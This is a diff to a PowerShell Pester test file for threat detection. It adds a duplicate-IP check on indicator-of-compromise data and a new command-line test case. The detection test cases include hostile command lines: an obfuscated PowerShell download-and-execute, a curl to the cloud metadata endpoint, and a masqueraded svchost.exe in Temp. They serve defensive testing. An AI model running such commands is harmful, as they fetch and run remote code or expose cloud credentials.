@@ -30,6 +30,9 @@ Describe 'IoC data' {
     It 'has only valid IPv4 addresses' {
         foreach ($ip in $IocIPs) { [System.Net.IPAddress]::TryParse($ip, [ref]$null) | Should -BeTrue -Because $ip }
     }
+    It 'has no duplicate IPs' {
+        @($IocIPs | Group-Object | Where-Object Count -gt 1).Count | Should -Be 0
+    }
     It 'has only SHA-256 hashes in lower case' {
         foreach ($h in $IocHashes.Keys) { $h | Should -MatchExactly '^[0-9a-f]{64}$' }
     }
@@ -47,6 +50,7 @@ Describe 'Command-line detection' {
         @{ Line = 'C:\Windows\Temp\svchost.exe --bypass' }
         @{ Line = "powershell.exe iex(irm('http:{0}{0}x'-f[char]47))" }
         @{ Line = 'curl.exe http://169.254.169.254/latest/meta-data/' }
+        @{ Line = 'cmd /c curl -s http://www.msftconnecttest.com/connecttest.txt && echo MARKEROK' }
     ) {
         $Line | Should -Match $CmdRegex
     }
